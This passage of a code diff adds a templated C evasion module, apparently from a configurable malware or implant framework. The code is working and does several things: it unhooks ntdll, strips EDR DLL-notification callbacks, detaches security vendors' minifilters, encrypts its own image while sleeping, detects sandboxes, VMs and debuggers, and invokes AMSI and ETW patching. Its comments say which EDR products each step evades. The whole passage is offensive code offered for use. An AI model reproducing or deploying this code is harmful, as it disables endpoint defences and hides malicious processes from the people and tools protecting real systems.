+    for (int i = 0; suspicious[i]; i++)
+        if (strstr(user, suspicious[i]) || strstr(comp, suspicious[i])) return 1;
+
+    return 0;
+}
+{% endif %}
+
+{% if "unhook" in mod.techniques %}
+static int unhook_ntdll(void) {
+    /* Primary path: open \KnownDlls\ntdll.dll named section object.
+       This avoids CreateFile on ntdll.dll which generates an ETW file-open event
+       logged as a strong IOC by CrowdStrike and SentinelOne. The KnownDlls
+       section is already memory-mapped (SEC_IMAGE), so offsets are VirtualAddress
+       relative. Fall back to disk read only if NtOpenSection is unavailable. */
+    typedef LONG NTSTATUS_U;
+    typedef struct { USHORT Length; USHORT MaximumLength; PWSTR Buffer; } _UNI_STR;
+    typedef struct {
+        ULONG Length; HANDLE RootDirectory; _UNI_STR *ObjectName;
+        ULONG Attributes; PVOID SecurityDescriptor; PVOID SecurityQOS;
+    } _OBJ_ATTR;
+    typedef NTSTATUS_U (NTAPI *fnNtOpenSection)(PHANDLE, DWORD, _OBJ_ATTR*);
+    typedef NTSTATUS_U (NTAPI *fnNtMapViewOfSection)(HANDLE, HANDLE, PVOID*,
+        ULONG_PTR, SIZE_T, PLARGE_INTEGER, PSIZE_T, DWORD, ULONG, ULONG);
+    typedef NTSTATUS_U (NTAPI *fnNtUnmapViewOfSection)(HANDLE, PVOID);
+
+    HMODULE hNt = GetModuleHandleA("ntdll.dll");
+    fnNtOpenSection    pNtOS = (fnNtOpenSection)GetProcAddress(hNt, "NtOpenSection");
+    fnNtMapViewOfSection pNtMV = (fnNtMapViewOfSection)GetProcAddress(hNt, "NtMapViewOfSection");
+    fnNtUnmapViewOfSection pNtUV = (fnNtUnmapViewOfSection)GetProcAddress(hNt, "NtUnmapViewOfSection");
+
+    LPVOID clean = NULL;
+    HANDLE hSect = NULL;
+    int image_mapped = 0;
+
+    if (pNtOS && pNtMV && pNtUV) {
+        wchar_t sname[] = L"\\KnownDlls\\ntdll.dll";
+        _UNI_STR ustr = { (USHORT)(sizeof(sname) - sizeof(wchar_t)), sizeof(sname), sname };
+        _OBJ_ATTR oa  = { sizeof(oa), NULL, &ustr, 0x40 /*OBJ_CASE_INSENSITIVE*/, NULL, NULL };
+        if (pNtOS(&hSect, SECTION_MAP_READ, &oa) == 0) {
+            SIZE_T viewSize = 0;
+            PVOID tmp = NULL;
+            if (pNtMV(hSect, GetCurrentProcess(), &tmp, 0, 0, NULL, &viewSize,
+                      1 /*ViewShare*/, 0, PAGE_READONLY) == 0) {
+                clean = tmp;
+                image_mapped = 1;
+            } else {
+                CloseHandle(hSect); hSect = NULL;
+            }
+        }
+    }
+
+    HANDLE hFile = NULL, hMap = NULL;
+    if (!clean) {
+        /* fallback: disk read — generates ETW file-open event */
+        hFile = CreateFileA("C:\\Windows\\System32\\ntdll.dll",
+                            GENERIC_READ, FILE_SHARE_READ, NULL,
+                            OPEN_EXISTING, 0, NULL);
+        if (hFile == INVALID_HANDLE_VALUE) return -1;
+        hMap = CreateFileMappingA(hFile, NULL, PAGE_READONLY, 0, 0, NULL);
+        if (!hMap) { CloseHandle(hFile); return -1; }
+        clean = MapViewOfFile(hMap, FILE_MAP_READ, 0, 0, 0);
+        if (!clean) { CloseHandle(hMap); CloseHandle(hFile); return -1; }
+    }
+
+    HMODULE hNtdll = GetModuleHandleA("ntdll.dll");
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)hNtdll;
+    PIMAGE_NT_HEADERS nt  = (PIMAGE_NT_HEADERS)((BYTE *)hNtdll + dos->e_lfanew);
+    PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (strcmp((char *)sec[i].Name, ".text") == 0) {
+            /* KnownDlls view is SEC_IMAGE → sections are at VirtualAddress.
+               Disk (raw file) view → sections are at PointerToRawData. */
+            BYTE *src  = image_mapped
+                ? (BYTE *)clean + sec[i].VirtualAddress
+                : (BYTE *)clean + sec[i].PointerToRawData;
+            DWORD sz   = image_mapped
+                ? sec[i].Misc.VirtualSize
+                : sec[i].SizeOfRawData;
+            DWORD old;
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+            if (pNtPVM)
+                _sc_VirtualProtect((BYTE *)hNtdll + sec[i].VirtualAddress,
+                                   sec[i].Misc.VirtualSize, PAGE_EXECUTE_READWRITE, &old);
+            else
+#endif
+{% endif %}
+            VirtualProtect((BYTE *)hNtdll + sec[i].VirtualAddress,
+                           sec[i].Misc.VirtualSize, PAGE_EXECUTE_READWRITE, &old);
+            memcpy((BYTE *)hNtdll + sec[i].VirtualAddress, src, sz);
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+            if (pNtPVM)
+                _sc_VirtualProtect((BYTE *)hNtdll + sec[i].VirtualAddress,
+                                   sec[i].Misc.VirtualSize, old, &old);
+            else
+#endif
+{% endif %}
+            VirtualProtect((BYTE *)hNtdll + sec[i].VirtualAddress,
+                           sec[i].Misc.VirtualSize, old, &old);
+            break;
+        }
+    }
+
+    if (image_mapped) {
+        pNtUV(GetCurrentProcess(), clean);
+        CloseHandle(hSect);
+    } else {
+        UnmapViewOfFile(clean);
+        CloseHandle(hMap);
+        CloseHandle(hFile);
+    }
+    return 0;
+}
+{% endif %}
+
+{% if "dll_notify_remove" in mod.techniques %}
+/* ── DLL notification callback removal ── */
+
+typedef struct _LDR_DLL_NOTIFICATION_ENTRY {
+    LIST_ENTRY List;
+    PVOID Callback;
+    PVOID Context;
+} LDR_DLL_NOTIFICATION_ENTRY;
+
+static int _get_module_range(HMODULE hMod, ULONG_PTR *base, ULONG_PTR *end) {
+    if (!hMod) return 0;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)hMod;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return 0;
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)((BYTE *)hMod + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return 0;
+    *base = (ULONG_PTR)hMod;
+    *end  = *base + nt->OptionalHeader.SizeOfImage;
+    return 1;
+}
+
+static int remove_dll_notification_callbacks(void) {
+    typedef NTSTATUS (NTAPI *fnLdrRegisterDllNotification)(
+        ULONG, PVOID, PVOID, PVOID *);
+    typedef NTSTATUS (NTAPI *fnLdrUnregisterDllNotification)(PVOID);
+
+    HMODULE hNtdll = GetModuleHandleA("ntdll.dll");
+    if (!hNtdll) return -1;
+
+    fnLdrRegisterDllNotification pReg =
+        (fnLdrRegisterDllNotification)GetProcAddress(hNtdll, "LdrRegisterDllNotification");
+    fnLdrUnregisterDllNotification pUnreg =
+        (fnLdrUnregisterDllNotification)GetProcAddress(hNtdll, "LdrUnregisterDllNotification");
+    if (!pReg || !pUnreg) return -1;
+
+    PVOID cookie = NULL;
+    NTSTATUS st = pReg(0, (PVOID)(ULONG_PTR)1, NULL, &cookie);
+    if (st != 0 || !cookie) return -1;
+
+    LDR_DLL_NOTIFICATION_ENTRY *self =
+        (LDR_DLL_NOTIFICATION_ENTRY *)cookie;
+    LIST_ENTRY *head = self->List.Flink;
+
+    static const char *edr_dlls[] = {
+        "MpClient.dll", "SentinelAgent.dll", "csagent.dll",
+        "CyMemDef64.dll", "CbsLite.dll", "InProcessClient.dll",
+        "EtwTi.dll", "mrt_module.dll", NULL
+    };
+
+    ULONG_PTR edr_ranges[16][2];
+    int edr_count = 0;
+    for (int i = 0; edr_dlls[i] && edr_count < 16; i++) {
+        HMODULE h = GetModuleHandleA(edr_dlls[i]);
+        if (h && _get_module_range(h, &edr_ranges[edr_count][0], &edr_ranges[edr_count][1]))
+            edr_count++;
+    }
+
+{% if mod.adaptive | default(false) %}
+    if (edr_count == 0) {
+        pUnreg(cookie);
+        return 0;
+    }
+{% endif %}
+
+    LIST_ENTRY *cur = head;
+    int removed = 0;
+    do {
+        LDR_DLL_NOTIFICATION_ENTRY *entry =
+            CONTAINING_RECORD(cur, LDR_DLL_NOTIFICATION_ENTRY, List);
+        LIST_ENTRY *next = cur->Flink;
+
+        if (entry != self && entry->Callback) {
+            ULONG_PTR cb = (ULONG_PTR)entry->Callback;
+            for (int i = 0; i < edr_count; i++) {
+                if (cb >= edr_ranges[i][0] && cb < edr_ranges[i][1]) {
+                    entry->List.Blink->Flink = entry->List.Flink;
+                    entry->List.Flink->Blink = entry->List.Blink;
+                    removed++;
+                    break;
+                }
+            }
+        }
+        cur = next;
+    } while (cur != head);
+
+    pUnreg(cookie);
+    return removed;
+}
+{% endif %}
+
+{% if "minifilter_remove" in mod.techniques %}
+/* ── minifilter altitude removal ── */
+
+typedef LONG NTSTATUS_MF;
+
+typedef struct _FILTER_FULL_INFORMATION {
+    ULONG NextEntryOffset;
+    ULONG FrameID;
+    ULONG NumberOfInstances;
+    USHORT FilterNameLength;
+    WCHAR FilterNameBuffer[1];
+} FILTER_FULL_INFORMATION;
+
+typedef LONG (WINAPI *fnFilterFindFirst)(
+    DWORD, PVOID, DWORD, LPDWORD, LPHANDLE);
+typedef LONG (WINAPI *fnFilterFindNext)(
+    HANDLE, DWORD, PVOID, DWORD, LPDWORD);
+typedef LONG (WINAPI *fnFilterFindClose)(HANDLE);
+typedef LONG (WINAPI *fnFilterDetach)(LPCWSTR, LPCWSTR, LPCWSTR);
+
+static int remove_edr_minifilters(void) {
+    HMODULE hFlt = LoadLibraryA("fltlib.dll");
+    if (!hFlt) return -1;
+
+    fnFilterFindFirst pFindFirst = (fnFilterFindFirst)GetProcAddress(hFlt, "FilterFindFirst");
+    fnFilterFindNext  pFindNext  = (fnFilterFindNext)GetProcAddress(hFlt, "FilterFindNext");
+    fnFilterFindClose pFindClose = (fnFilterFindClose)GetProcAddress(hFlt, "FilterFindClose");
+    fnFilterDetach    pDetach    = (fnFilterDetach)GetProcAddress(hFlt, "FilterDetach");
+
+    if (!pFindFirst || !pFindNext || !pFindClose || !pDetach)
+        return -1;
+
+    static const WCHAR *edr_filters[] = {
+        L"WdFilter",           /* Windows Defender */
+        L"SentinelMonitor",    /* SentinelOne */
+        L"csagent",            /* CrowdStrike */
+        L"CylanceDrv",         /* Cylance */
+        L"CbDefenseFilter",    /* Carbon Black */
+        L"bdselfpr",           /* Bitdefender */
+        L"SophosED",           /* Sophos */
+        L"symevnt",            /* Symantec/Broadcom */
+        L"ehdrv",              /* ESET */
+        L"klif",               /* Kaspersky */
+        NULL
+    };
+
+    BYTE buf[4096];
+    DWORD needed = 0;
+    HANDLE hFind = NULL;
+
+    LONG hr = pFindFirst(2, buf, sizeof(buf), &needed, &hFind);
+    if (hr != 0) return -1;
+
+    int removed = 0;
+    do {
+        FILTER_FULL_INFORMATION *info = (FILTER_FULL_INFORMATION *)buf;
+        WCHAR name[260];
+        int len = info->FilterNameLength / sizeof(WCHAR);
+        if (len > 259) len = 259;
+        memcpy(name, info->FilterNameBuffer, len * sizeof(WCHAR));
+        name[len] = L'\0';
+
+        for (int i = 0; edr_filters[i]; i++) {
+            if (_wcsicmp(name, edr_filters[i]) == 0) {
+                WCHAR vol[] = L"C:\\";
+                if (pDetach(name, vol, NULL) == 0)
+                    removed++;
+                break;
+            }
+        }
+
+        hr = pFindNext(hFind, 2, buf, sizeof(buf), &needed);
+    } while (hr == 0);
+
+    pFindClose(hFind);
+    return removed;
+}
+{% endif %}
+
+{% if "sleep_obf" in mod.techniques or mod.techniques is not defined %}
+
+#ifdef _WIN64
+
+typedef struct { DWORD Length; DWORD MaximumLength; PVOID Buffer; } USTRING;
+
+typedef NTSTATUS (WINAPI  *fnSysFunc032)(USTRING*, USTRING*);
+typedef NTSTATUS (NTAPI   *fnNtContinue)(PCONTEXT, BOOLEAN);
+typedef HANDLE   (WINAPI  *fnCreateTimerQueue)(void);
+typedef BOOL     (WINAPI  *fnCreateTimerQueueTimer)(PHANDLE, HANDLE, WAITORTIMERCALLBACK, PVOID, DWORD, DWORD, ULONG);
+typedef BOOL     (WINAPI  *fnDeleteTimerQueueEx)(HANDLE, HANDLE);
+
+/* Stacks from the previous ekko_sleep call, freed at the start of the next one.
+   This prevents a use-after-free crash: ctx[4]'s pool thread executes
+   RtlExitUserThread (which has a non-trivial stack frame inside 'stacks') after
+   SetEvent wakes us; a fixed Sleep(N) is not a reliable barrier. */
+static BYTE *_ekko_stale_stacks = NULL;
+
+static void ekko_sleep(DWORD ms) {
+
+    /* Free the stacks left over from the previous call.  By definition, those
+       pool threads have been dead for at least one full sleep interval. */
+    if (_ekko_stale_stacks) {
+        VirtualFree(_ekko_stale_stacks, 0, MEM_RELEASE);
+        _ekko_stale_stacks = NULL;
+    }
+
+    HMODULE hNtdll  = GetModuleHandleA("ntdll.dll");
+    HMODULE hKernel = GetModuleHandleA("kernel32.dll");
+
+    fnNtContinue pNtContinue = (fnNtContinue)GetProcAddress(hNtdll, "NtContinue");
+    fnSysFunc032 pSF032 = (fnSysFunc032)GetProcAddress(
+        LoadLibraryA("advapi32.dll"), "SystemFunction032");
+
+    if (!pNtContinue || !pSF032) { Sleep(ms); return; }
+
+    fnCreateTimerQueue pCTQ = (fnCreateTimerQueue)GetProcAddress(hKernel, "CreateTimerQueue");
+    fnCreateTimerQueueTimer pCTQT = (fnCreateTimerQueueTimer)GetProcAddress(hKernel, "CreateTimerQueueTimer");
+    fnDeleteTimerQueueEx pDTQE = (fnDeleteTimerQueueEx)GetProcAddress(hKernel, "DeleteTimerQueueEx");
+
+    void *pVP     = (void*)GetProcAddress(hKernel, "VirtualProtect");
+    void *pSetEvt  = (void*)GetProcAddress(hKernel, "SetEvent");
+    void *pRtlExit = (void*)GetProcAddress(hNtdll, "RtlExitUserThread");
+
+    if (!pCTQ || !pCTQT || !pDTQE || !pVP || !pSetEvt || !pRtlExit) {
+        Sleep(ms); return;
+    }
+
+    HMODULE hSelf = GetModuleHandleA(NULL);
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER*)hSelf;
+    IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS*)((BYTE*)hSelf + dos->e_lfanew);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+
+    PVOID imgBase = (PVOID)hSelf;
+    DWORD imgSize = nt->OptionalHeader.SizeOfImage;
+
+    /* Compute a safe XOR/protect range: only sections with IMAGE_SCN_MEM_READ.
+       This excludes covirt VM sections (MEM_EXECUTE|MEM_WRITE, no MEM_READ)
+       whose PAGE_EXECUTE_WRITECOPY mapping causes VirtualProtect to fail
+       when the range spans them, corrupting the XOR cycle. */
+    DWORD safeSize = 0;
+    {
+        WORD _ns = nt->FileHeader.NumberOfSections;
+        for (WORD _si = 0; _si < _ns; _si++) {
+            if (sec[_si].Characteristics & 0x40000000u) { /* IMAGE_SCN_MEM_READ */
+                DWORD _end = sec[_si].VirtualAddress + sec[_si].Misc.VirtualSize;
+                if (_end > safeSize) safeSize = _end;
+            }
+        }
+        if (!safeSize || safeSize > imgSize) safeSize = imgSize;
+    }
+
+{% if "sleep_mask_v2" in mod.techniques %}
+    /* Generation 2: 32-byte key from the cycle counter, the performance
+       counter, the tick count and the process id. No single source is enough
+       on its own, and none of them is a constant in the file. */
+    BYTE xorKey[32];
+    {
+        LARGE_INTEGER pc2;
+        QueryPerformanceCounter(&pc2);
+        unsigned long long rdtsc = __rdtsc();
+        DWORD tick = GetTickCount();
+        DWORD pid  = GetCurrentProcessId();
+        for (int i = 0; i < 32; i++) {
+            unsigned long long mix = rdtsc ^ ((unsigned long long)tick << 17)
+                                   ^ ((unsigned long long)pid << 41)
+                                   ^ (unsigned long long)pc2.QuadPart << i;
+            mix ^= mix >> 33; mix *= 0xff51afd7ed558ccdULL;
+            mix ^= mix >> 29;
+            xorKey[i] = (BYTE)mix;
+        }
+    }
+{% else %}
+    BYTE xorKey[16];
+    LARGE_INTEGER pc;
+    QueryPerformanceCounter(&pc);
+    for (int i = 0; i < 16; i++)
+        xorKey[i] = (BYTE)((pc.QuadPart >> (i % 8)) ^ (i * 0x37));
+{% endif %}
+
+    USTRING imgData = { safeSize, safeSize, imgBase };
+{% if "sleep_mask_v2" in mod.techniques %}
+    USTRING keyData = { 32, 32, xorKey };
+{% else %}
+    USTRING keyData = { 16, 16, xorKey };
+{% endif %}
+
+    HANDLE hDoneEvt = CreateEventW(NULL, FALSE, FALSE, NULL);
+    if (!hDoneEvt) { Sleep(ms); return; }
+
+    /* snapshot background threads before suspension */
+    DWORD _cur_tid = GetCurrentThreadId();
+    DWORD _cur_pid = GetCurrentProcessId();
+    DWORD _pre_tids[64]; int _n_pre = 0;
+    {
+        HANDLE _hs = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+        if (_hs != INVALID_HANDLE_VALUE) {
+            THREADENTRY32 _te; _te.dwSize = sizeof(_te);
+            if (Thread32First(_hs, &_te)) {
+                do {
+                    if (_te.th32OwnerProcessID == _cur_pid &&
+                        _te.th32ThreadID != _cur_tid && _n_pre < 64)
+                        _pre_tids[_n_pre++] = _te.th32ThreadID;
+                } while (Thread32Next(_hs, &_te));
+            }
+            CloseHandle(_hs);
+        }
+    }
+
+    BYTE *stacks = (BYTE*)VirtualAlloc(NULL, 0x5000, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!stacks) { CloseHandle(hDoneEvt); Sleep(ms); return; }
+
+    DWORD oldProt1 = 0, oldProt2 = 0;
+
+    CONTEXT ctxBase;
+    memset(&ctxBase, 0, sizeof(CONTEXT));
+    ctxBase.ContextFlags = CONTEXT_FULL;
+    RtlCaptureContext(&ctxBase);
+
+    #define SETUP_CTX(ctx, stk_off, fn, a1, a2, a3, a4)           \
+        do {                                                        \
+            memcpy(&(ctx), &ctxBase, sizeof(CONTEXT));              \
+            (ctx).Rsp = (DWORD64)(stacks + (stk_off) + 0xF00);    \
+            (ctx).Rsp &= ~0xFULL;               \
+            (ctx).Rsp -= 8;                 \
+            *(DWORD64*)((ctx).Rsp) = (DWORD64)(pRtlExit);         \
+            (ctx).Rip = (DWORD64)(fn);                              \
+            (ctx).Rcx = (DWORD64)(a1);                              \
+            (ctx).Rdx = (DWORD64)(a2);                              \
+            (ctx).R8  = (DWORD64)(a3);                              \
+            (ctx).R9  = (DWORD64)(a4);                              \
+        } while(0)
+
+    /* Five callbacks, each running on a fresh thread-pool thread (no WT_EXECUTEINTIMERTHREAD).
+       Absolute time-based delays ensure correct ordering without needing serialization:
+         [0] T + base_delay:         VirtualProtect  PAGE_READWRITE   (hide image)
+         [1] T + 2*base_delay:       SystemFunction032 encrypt
+         [2] T + 2*base_delay + ms:  SystemFunction032 decrypt        (ms of obfuscation)
+         [3] T + 3*base_delay + ms:  VirtualProtect  PAGE_EXECUTE_READWRITE
+         [4] T + 4*base_delay + ms:  SetEvent done                    (wake main thread)
+       The main thread blocks on hDoneEvt; all system-API calls happen on pool threads
+       so no image code executes during the encrypted window. */
+    DWORD base_delay = {{ mod.obf_step_ms | default(100) }};
+    CONTEXT ctx[5];
+
+    SETUP_CTX(ctx[0], 0x0000, pVP,     imgBase,  safeSize, PAGE_READWRITE,         &oldProt1);
+    SETUP_CTX(ctx[1], 0x1000, pSF032,  &imgData, &keyData, 0, 0);
+    SETUP_CTX(ctx[2], 0x2000, pSF032,  &imgData, &keyData, 0, 0);
+    SETUP_CTX(ctx[3], 0x3000, pVP,     imgBase,  safeSize, PAGE_EXECUTE_READWRITE, &oldProt2);
+    SETUP_CTX(ctx[4], 0x4000, pSetEvt, hDoneEvt, 0, 0, 0);
+
+    #undef SETUP_CTX
+
+    /* suspend background threads before starting timers */
+    HANDLE _susp_h[64]; int _n_susp = 0;
+    for (int _i = 0; _i < _n_pre; _i++) {
+        HANDLE _ht = OpenThread(THREAD_SUSPEND_RESUME, FALSE, _pre_tids[_i]);
+        if (_ht) { SuspendThread(_ht); _susp_h[_n_susp++] = _ht; }
+    }
+
+    HANDLE hTimerQueue = pCTQ();
+    if (!hTimerQueue) {
+        for (int _i = 0; _i < _n_susp; _i++) { ResumeThread(_susp_h[_i]); CloseHandle(_susp_h[_i]); }
+        VirtualFree(stacks, 0, MEM_RELEASE); CloseHandle(hDoneEvt); Sleep(ms); return;
+    }
+
+    HANDLE hTimers[5] = {0};
+    DWORD delays[5] = {
+        base_delay,
+        2 * base_delay,
+        2 * base_delay + ms,
+        3 * base_delay + ms,
+        4 * base_delay + ms,
+    };
+    for (int i = 0; i < 5; i++) {
+        pCTQT(&hTimers[i], hTimerQueue,
+               (WAITORTIMERCALLBACK)pNtContinue, &ctx[i],
+               delays[i], 0, 0);
+    }
+
+    WaitForSingleObject(hDoneEvt, 4 * base_delay + ms + 2000);
+
+    /* Unconditionally restore executable protection.  Normally ctx[3] has already
+       done this, but timer-queue delivery order under thread-pool pressure is not
+       strictly guaranteed, so ensure we are never left with a non-executable image
+       before returning to caller. */
+    {
+        BOOL (WINAPI *_vp)(LPVOID, SIZE_T, DWORD, PDWORD) = (void*)pVP;
+{% if "sleep_mask_v2" in mod.techniques %}
+        /* Generation 2 restores the normal image protection instead of leaving
+           the whole image PAGE_EXECUTE_READWRITE, which a memory scanner reads
+           as a mask artefact. */
+        _vp(imgBase, safeSize, PAGE_EXECUTE_READ, &oldProt2);
+{% else %}
+        _vp(imgBase, safeSize, PAGE_EXECUTE_READWRITE, &oldProt2);
+{% endif %}
+    }
+
+    /* resume background threads */
+    for (int _i = 0; _i < _n_susp; _i++) {
+        ResumeThread(_susp_h[_i]);
+        CloseHandle(_susp_h[_i]);
+    }
+
+    /* Use NULL (async delete) — callbacks terminate via RtlExitUserThread so
+       they never "return", and INVALID_HANDLE_VALUE would block forever. */
+    pDTQE(hTimerQueue, NULL);
+
+    /* Do NOT free 'stacks' here.  ctx[4]'s pool thread called SetEvent and is
+       now executing RtlExitUserThread, whose own stack frame sits inside
+       stacks+0x4000..0x4FFF.  RtlExitUserThread calls LdrShutdownThread
+       (DLL_THREAD_DETACH for every loaded DLL) which can take well over 50 ms on
+       a busy system — any fixed sleep is an unreliable barrier.  Instead, store
+       the pointer and free it at the start of the NEXT ekko_sleep call, by which
+       time the pool thread is guaranteed long dead. */
+    _ekko_stale_stacks = stacks;
+    CloseHandle(hDoneEvt);
+{% if "sleep_mask_v2" in mod.techniques %}
+    memset(xorKey, 0, 32);
+{% endif %}
+}
+
+static void sleep_obfuscated(DWORD ms) {
+    ekko_sleep(ms);
+}
+
+#else 
+
+static void sleep_obfuscated(DWORD ms) {
+    HANDLE hTimer = CreateWaitableTimerA(NULL, TRUE, NULL);
+    if (hTimer) {
+        LARGE_INTEGER due;
+        due.QuadPart = -(LONGLONG)ms * 10000;
+        SetWaitableTimer(hTimer, &due, 0, NULL, NULL, FALSE);
+        WaitForSingleObject(hTimer, INFINITE);
+        CloseHandle(hTimer);
+    } else {
+        Sleep(ms);
+    }
+}
+
+#endif
+
+{% endif %}
+
+#endif
+
+#ifndef _WIN32
+
+{% if "sandbox_detect" in mod.techniques or mod.techniques is not defined %}
+static int file_exists(const char *path) {
+    struct stat st;
+    return stat(path, &st) == 0;
+}
+
+static int file_contains(const char *path, const char *needle) {
+    FILE *f = fopen(path, "r");
+    if (!f) return 0;
+    char line[512];
+    while (fgets(line, sizeof(line), f)) {
+        if (strstr(line, needle)) { fclose(f); return 1; }
+    }
+    fclose(f);
+    return 0;
+}
+
+static int detect_sandbox_linux(void) {
+    struct sysinfo si;
+    if (sysinfo(&si) == 0) {
+        long ncpu = sysconf(_SC_NPROCESSORS_ONLN);
+        if (ncpu > 0 && ncpu < {{ mod.min_cpus | default(2) }}) return 1;
+
+        unsigned long long ram = (unsigned long long)si.totalram * si.mem_unit;
+        if (ram < ({{ mod.min_ram_gb | default(4) }}ULL * 1024 * 1024 * 1024)) return 1;
+
+        if (si.uptime < {{ mod.min_uptime_secs | default(600) }}) return 1;
+    }
+
+    {
+        FILE *f = fopen("/proc/self/status", "r");
+        if (f) {
+            char line[256];
+            while (fgets(line, sizeof(line), f)) {
+                if (strncmp(line, "TracerPid:", 10) == 0) {
+                    int pid = atoi(line + 10);
+                    if (pid > 0) { fclose(f); return 1; }
+                    break;
+                }
+            }
+            fclose(f);
+        }
+    }
+
+    if (file_exists("/.dockerenv")) return 1;
+    if (file_contains("/proc/1/cgroup", "docker")) return 1;
+    if (file_contains("/proc/1/cgroup", "lxc")) return 1;
+    if (file_contains("/proc/1/cgroup", "kubepods")) return 1;
+
+    {
+        const char *vm_indicators[] = {
+            "/sys/class/dmi/id/product_name",
+            "/sys/class/dmi/id/sys_vendor",
+            "/sys/class/dmi/id/board_vendor",
+            NULL
+        };
+        const char *vm_strings[] = {
+            "VirtualBox", "VMware", "QEMU", "KVM", "Xen",
+            "Bochs", "Parallels", "innotek",
+            NULL
+        };
+        for (int i = 0; vm_indicators[i]; i++) {
+            FILE *f = fopen(vm_indicators[i], "r");
+            if (!f) continue;
+            char buf[256] = {0};
+            fgets(buf, sizeof(buf), f);
+            fclose(f);
+            for (int j = 0; vm_strings[j]; j++) {
+                if (strstr(buf, vm_strings[j])) return 1;
+            }
+        }
+    }
+
+    {
+        static const char *analysis_procs[] = {
+            "strace", "ltrace", "gdb", "lldb", "radare2",
+            "r2", "ida", "ghidra", "wireshark", "tcpdump",
+            "volatility", "perf", "bpftrace", "sysdig",
+            NULL
+        };
+        DIR *d = opendir("/proc");
+        if (d) {
+            struct dirent *ent;
+            while ((ent = readdir(d)) != NULL) {
+                if (ent->d_name[0] < '1' || ent->d_name[0] > '9') continue;
+                char path[128];
+                snprintf(path, sizeof(path), "/proc/%s/comm", ent->d_name);
+                FILE *f = fopen(path, "r");
+                if (!f) continue;
+                char comm[64] = {0};
+                fgets(comm, sizeof(comm), f);
+                fclose(f);
+                char *nl = strchr(comm, '\n');
+                if (nl) *nl = '\0';
+                for (int i = 0; analysis_procs[i]; i++) {
+                    if (strcmp(comm, analysis_procs[i]) == 0) {
+                        closedir(d);
+                        return 1;
+                    }
+                }
+            }
+            closedir(d);
+        }
+    }
+
+    {
+        const char *user = getenv("USER");
+        if (user) {
+            static const char *suspicious[] = {
+                "sandbox", "malware", "virus", "sample", "test",
+                "analysis", "cuckoo", "joe", "anubis", NULL
+            };
+            for (int i = 0; suspicious[i]; i++) {
+                if (strstr(user, suspicious[i])) return 1;
+            }
+        }
+    }
+
+    return 0;
+}
+{% endif %}
+
+{% if "sleep_obf" in mod.techniques or mod.techniques is not defined %}
+static void sleep_obfuscated_linux(unsigned int ms) {
+    struct timespec ts;
+    ts.tv_sec  = ms / 1000;
+    ts.tv_nsec = (ms % 1000) * 1000000L;
+    nanosleep(&ts, NULL);
+}
+{% endif %}
+
+{% if mod.adaptive | default(false) %}
+static void fingerprint_edr_linux(void) {
+    static const char *sec_names[] = {
+        "falcon-sensor", "falcon-sensor-b",
+        "SentinelAgent", "sentinelctl",
+        "clamd", "freshclam",
+        "ds_agent",
+        "cbagentd", "cbdaemon",
+        "sophosd", "savscand",
+        NULL
+    };
+    DIR *d = opendir("/proc");
+    if (!d) return;
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL) {
+        if (ent->d_name[0] < '1' || ent->d_name[0] > '9') continue;
+        char path[128];
+        snprintf(path, sizeof(path), "/proc/%s/comm", ent->d_name);
+        FILE *f = fopen(path, "r");
+        if (!f) continue;
+        char comm[64] = {0};
+        fgets(comm, sizeof(comm), f);
+        fclose(f);
+        char *nl = strchr(comm, '\n');
+        if (nl) *nl = '\0';
+        for (int i = 0; sec_names[i]; i++) {
+            if (strcmp(comm, sec_names[i]) == 0) {
+                break;
+            }
+        }
+    }
+    closedir(d);
+}
+{% endif %}
+
+#endif
+
+int mod_evasion_tick(const char *host, int port) {
+    (void)host; (void)port;
+    static int initialized = 0;
+    if (initialized) return 0;
+
+#ifdef _WIN32
+
+{% if mod.adaptive | default(false) %}
+    fingerprint_edr();
+{% endif %}
+
+{% if "indirect_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    _sc_init();
+#endif
+{% endif %}
+
+{% if "sandbox_detect" in mod.techniques or mod.techniques is not defined %}
+    if (detect_sandbox()) {
+{% if mod.sandbox_action == "sleep_long" %}
+        Sleep(3600000);
+{% elif mod.sandbox_action == "crash" %}
+        *((int *)0) = 0;
+{% else %}
+        ExitProcess(0);
+{% endif %}
+    }
+{% endif %}
+
+{% if "unhook" in mod.techniques %}
+    unhook_ntdll();
+{% endif %}
+
+{% if "hwbp_syscalls" in mod.techniques %}
+#ifdef _WIN64
+    hwbp_syscalls_init();
+#endif
+{% endif %}
+
+{% if "dll_notify_remove" in mod.techniques %}
+    remove_dll_notification_callbacks();
+{% endif %}
+
+{% if "minifilter_remove" in mod.techniques %}
+    remove_edr_minifilters();
+{% endif %}
+
+{% if mod.adaptive | default(false) %}
+    {
+        int _skip_hwbp = g_fp.has_crowdstrike || g_fp.has_sentinel || g_fp.has_cylance;
+{% else %}
+    {
+        int _skip_hwbp = 0;
+{% endif %}
+
+{% if "amsi_patch" in mod.techniques or "etw_patch" in mod.techniques %}
+#ifdef _WIN64
+        if (!_skip_hwbp)
+            _hwbp_install_all_threads();
+{% if "amsi_patch" in mod.techniques %}
+        if (_skip_hwbp || !_hwbp_amsi_ok)
+            patch_amsi_direct();
+{% endif %}
+{% if "etw_patch" in mod.techniques %}
+        if (_skip_hwbp || !_hwbp_etw_ok) {
+            if (patch_etw_nttrace() != 0)
+                patch_etw_eventwrite();
+        }
+{% endif %}
+#else
+{% if "amsi_patch" in mod.techniques %}
+        patch_amsi_direct();
+{% endif %}
+{% if "etw_patch" in mod.techniques %}
+        if (patch_etw_nttrace() != 0)
+            patch_etw_eventwrite();
+{% endif %}
+#endif
+{% endif %}
+    }
+
+{% if "memory_cloak" in mod.techniques %}
